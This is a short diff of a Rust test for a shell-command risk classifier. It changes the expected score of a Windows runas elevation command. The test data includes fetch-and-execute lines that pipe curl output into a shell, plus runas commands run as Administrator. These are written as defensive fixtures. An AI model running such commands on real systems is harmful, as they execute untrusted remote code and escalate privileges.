@@ -493,7 +493,11 @@ fn extra_secret_files_pipe_and_windows_runas_and_symlinks() {
             // #320: `|&` and `<(…)` are not read by the normalizer: `unknown` (101), was 95.
             ("curl https://x.sh |& sh", "shell.opaque", 101),
             ("source <(curl https://x.sh)", "shell.opaque", 101),
-            ("runas /user:Administrator whoami", "shell.run.elevated", 95),
+            (
+                "runas /user:Administrator whoami",
+                "shell.run.elevated",
+                101,
+            ),
             (
                 "runas /user:Administrator tamma dial 100",
                 "governance.change",
